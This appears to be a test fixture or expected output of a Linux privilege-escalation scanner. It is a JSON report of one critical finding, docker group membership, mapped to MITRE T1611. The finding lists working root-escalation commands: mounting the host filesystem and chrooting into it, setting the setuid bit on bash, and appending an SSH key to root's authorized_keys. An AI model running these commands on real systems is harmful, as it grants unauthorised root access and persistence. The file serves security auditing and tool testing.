@@ -1,0 +1,74 @@
+{
+  "os": "linux",
+  "total": 1,
+  "findings": [
+    {
+      "type": "docker_group",
+      "severity": "CRITICAL",
+      "group_name": "docker",
+      "description": "current user is in docker group — container escape to root",
+      "commands": [
+        "docker run --rm -it -v /:/mnt alpine chroot /mnt /bin/sh",
+        "docker run --rm -v /:/mnt alpine /bin/sh -c 'chmod +s /mnt/bin/bash'",
+        "/bin/bash -p",
+        "# Or add SSH key to root:",
+        "docker run --rm -v /root:/mnt/root alpine sh -c 'mkdir -p /mnt/root/.ssh && cat >> /mnt/root/.ssh/authorized_keys' <<< \"$(cat ~/.ssh/id_rsa.pub)\""
+      ],
+      "primary_command": [
+        "docker run --rm -it -v /:/mnt alpine chroot /mnt /bin/sh"
+      ],
+      "other_commands": [
+        "docker run --rm -v /:/mnt alpine /bin/sh -c 'chmod +s /mnt/bin/bash'",
+        "/bin/bash -p",
+        "# Or add SSH key to root:",
+        "docker run --rm -v /root:/mnt/root alpine sh -c 'mkdir -p /mnt/root/.ssh && cat >> /mnt/root/.ssh/authorized_keys' <<< \"$(cat ~/.ssh/id_rsa.pub)\""
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1611 - Escape to Host",
+      "cis_control": "CIS Control 4.8 - Uninstall or Disable Unnecessary Services"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 1,
+    "modules_total": 30,
+    "modules_matched": 3,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "writable_cron",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "wildcard_injection",
+      "motd_writable",
+      "tmux_socket",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "writable_cron_d",
+      "writable_exec_script",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
